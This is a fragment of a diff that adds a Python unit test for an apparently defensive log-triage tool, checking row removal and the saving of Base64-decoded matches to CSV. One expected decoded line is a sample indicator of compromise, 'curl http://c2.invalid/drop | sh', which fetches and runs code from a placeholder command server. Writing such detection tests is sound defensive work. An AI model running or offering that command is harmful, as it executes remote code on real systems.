+                matches, source_label="dec_triage", case_sensitive=False, use_color=False,
+                default_decoded_path="/tmp/triage_decoded.csv",
+            )
+            self.assertEqual(rc, 0)
+        self.assertTrue(any(a.startswith("--bind=alt-d:execute(") and "--_triage save-decoded" in a for a in seen_cmds[0]), seen_cmds[0])
+
+        # 2. Remove row 2 via --_triage remove, then save-decoded (all kept vs --decoded-only vs override path)
+        with tempfile.TemporaryDirectory(prefix="mh_triage_dec_") as tmp:
+            idx_path = os.path.join(tmp, "records.jsonl")
+            fzf_in = os.path.join(tmp, "fzf_input.txt")
+            state_path = os.path.join(tmp, "triage_state.json")
+            orig_csv = os.path.join(tmp, "orig.csv")
+            lh._write_matches_to_path(matches, orig_csv)
+            default_dec_csv = lh._default_decoded_path(orig_csv)
+
+            offsets = []
+            with open(idx_path, "wb") as ifh, open(fzf_in, "w", encoding="utf-8") as ffh:
+                for i, m in enumerate(matches, 1):
+                    off = ifh.tell()
+                    offsets.append(off)
+                    rec = {
+                        "idx": i, "total": len(matches), "file": m.file, "line_no": m.line_no,
+                        "ts": m.ts, "ts_epoch": m.ts_epoch, "keyword": m.keyword, "match": m.match_text,
+                        "line": m.line, "context_before": [], "context_after": [], "case_sensitive": False,
+                        "source": m.source, "hostname": m.hostname,
+                    }
+                    ifh.write((json.dumps(rec) + "\n").encode("utf-8"))
+                    ffh.write(f"{i}\t{off}\t{m.line}\n")
+
+            lh._save_triage_state(state_path, {
+                "removed": [], "history": [], "dirty": False,
+                "default_save_path": lh._default_cleaned_path(orig_csv),
+                "last_saved_path": "",
+                "default_decoded_path": default_dec_csv,
+                "last_decoded_path": "",
+            })
+
+            rm_file = os.path.join(tmp, "rm.txt")
+            with open(rm_file, "w", encoding="utf-8") as rfh:
+                rfh.write(f"{offsets[1]}\n")
+            p_rm = subprocess.run(
+                [sys.executable, "-B", script, "--_triage", "remove", state_path, fzf_in, rm_file],
+                stdin=subprocess.DEVNULL, capture_output=True, text=True,
+            )
+            self.assertEqual(p_rm.returncode, 0, p_rm.stderr)
+            self.assertTrue(lh._load_triage_state(state_path)["dirty"])
+
+            # Default decoded save writes both kept rows (#1 decoded recursively, #3 plain)
+            p_sd = subprocess.run(
+                [sys.executable, "-B", script, "--_triage", "save-decoded", state_path, idx_path, "--no-tui"],
+                stdin=subprocess.DEVNULL, capture_output=True, text=True,
+            )
+            self.assertEqual(p_sd.returncode, 0, p_sd.stderr)
+            self.assertTrue(os.path.isfile(default_dec_csv))
+            with open(default_dec_csv, encoding="utf-8", newline="") as dfh:
+                d_rows = list(csv.DictReader(dfh))
+            self.assertEqual(len(d_rows), 2)
+            self.assertEqual(d_rows[0]["decoded_line"], "2026-12-14 09:00:00 ioc payload=curl http://c2.invalid/drop | sh")
+            self.assertEqual(d_rows[0]["b64_max_depth"], "2")
+            self.assertEqual(d_rows[1]["line"], "2026-12-14 09:02:00 ioc plain kept event")
+            self.assertEqual(d_rows[1]["b64_count"], "0")
+            self.assertFalse(lh._load_triage_state(state_path)["dirty"])
+            with open(orig_csv, encoding="utf-8", newline="") as ofh:
+                self.assertEqual(len(list(csv.DictReader(ofh))), 3)
+
+            # Custom path + --decoded-only keeps only kept Base64 row (#1)
+            custom_only = os.path.join(tmp, "kept_only_b64.csv")
+            p_sd_only = subprocess.run(
+                [
+                    sys.executable, "-B", script, "--_triage", "save-decoded", state_path, idx_path,
+                    "--decode-csv", custom_only, "--decoded-only", "--no-tui",
+                ],
+                stdin=subprocess.DEVNULL, capture_output=True, text=True,
+            )
+            self.assertEqual(p_sd_only.returncode, 0, p_sd_only.stderr)
+            with open(custom_only, encoding="utf-8", newline="") as cfh:
+                c_rows = list(csv.DictReader(cfh))
+            self.assertEqual(len(c_rows), 1)
+            self.assertEqual(c_rows[0]["hostname"], "web01")
+            self.assertEqual(c_rows[0]["b64_max_depth"], "2")
+
+
+if __name__ == "__main__":
+    unittest.main()
